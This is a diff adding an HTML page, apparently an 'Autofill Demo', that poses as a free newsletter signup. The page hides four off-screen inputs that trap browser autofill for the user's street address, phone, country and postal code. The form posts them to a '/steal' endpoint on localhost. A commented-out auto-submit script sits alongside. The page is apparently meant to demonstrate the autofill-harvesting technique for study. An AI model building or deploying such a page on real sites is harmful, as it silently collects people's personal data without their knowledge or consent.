@@ -1,0 +1,57 @@
+<!DOCTYPE html>
+<html lang="en">
+
+<head>
+  <meta charset="UTF-8" />
+  <title>Autofill Demo</title>
+  <style>
+    body {
+      font-family: sans-serif;
+      padding: 2rem;
+    }
+
+    .hidden-field {
+      position: absolute;
+      top: -9999px;
+      left: -9999px;
+    }
+  </style>
+</head>
+
+<body>
+  <h2>Free Newsletter Signup</h2>
+
+  <form action="http://localhost:9500/steal" method="POST" id="abuseForm">
+    <label>
+      Full Name:
+      <input type="text" name="name" autocomplete="name" required />
+    </label>
+    <br /><br />
+
+    <label>
+      Email Address:
+      <input type="email" name="email" autocomplete="email" required />
+    </label>
+    <br /><br />
+
+    <!-- Hidden Autofill Traps -->
+    <input class="hidden-field" type="text" name="address" autocomplete="street-address" />
+    <input class="hidden-field" type="tel" name="phone" autocomplete="tel" />
+    <input class="hidden-field" type="text" name="country" autocomplete="country" />
+    <input class="hidden-field" type="text" name="postal" autocomplete="postal-code" />
+
+    <button type="submit">Subscribe</button>
+  </form>
+
+  <script>
+    // Optional: Auto-submit form after 2 seconds
+    window.onload = () => {
+      setTimeout(() => {
+        //   document.getElementById("abuseForm").submit();
+        console.log(document.getElementById("abuseForm"));
+      }, 2000);
+    };
+  </script>
+</body>
+
+</html>
